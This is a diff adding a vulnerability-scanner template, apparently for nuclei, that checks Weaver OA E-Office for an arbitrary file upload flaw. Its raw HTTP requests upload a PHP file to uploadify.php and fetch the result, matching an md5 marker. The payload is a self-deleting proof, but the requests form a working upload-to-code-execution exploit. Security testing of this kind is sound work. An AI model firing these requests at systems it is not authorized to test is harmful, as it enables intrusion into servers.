@@ -1,0 +1,68 @@
+id: weaver-uploadify-file-upload
+name: OA E-Office Uploadify - Arbitrary File Upload
+author: SleepingBag945
+severity: critical
+description: OA E-Office Uploadify is vulnerable to arbitrary file upload.
+tags:
+- weaver
+- e-office
+- oa
+- intrusive
+- rce
+- fileupload
+- vuln
+- nuclei
+references:
+- https://github.com/w-digital-scanner/w9scan/blob/master/plugins/weaver_oa/2158.py
+info:
+  imported-from: nuclei
+variables:
+  filename: oxrna
+  string: weaver-uploadify-file-upload
+requests:
+- raw:
+  - 'GET /general/weibo/javascript/uploadify/uploadify.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'POST /general/weibo/javascript/uploadify/uploadify.php HTTP/1.1
+
+    Host: {{Host}}
+
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+
+    Accept: */*
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryjetvpuye
+
+    Accept-Encoding: gzip
+
+
+    ------WebKitFormBoundaryjetvpuye
+
+    Content-Disposition: form-data; name="Filedata"; filename="oxrna.php"
+
+    Content-Type: application/octet-stream
+
+
+    <?php echo md5("weaver-uploadify-file-upload");unlink(__FILE__);?>
+
+    ------WebKitFormBoundaryjetvpuye--'
+  - 'GET /attachment/personal/_temp.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_2, 'imageSrc') && contains(body_2, 'height')
+  - type: dsl
+    dsl:
+    - contains(body_3, "85d8b195bdfe1209cfa07f6e701a54bc")
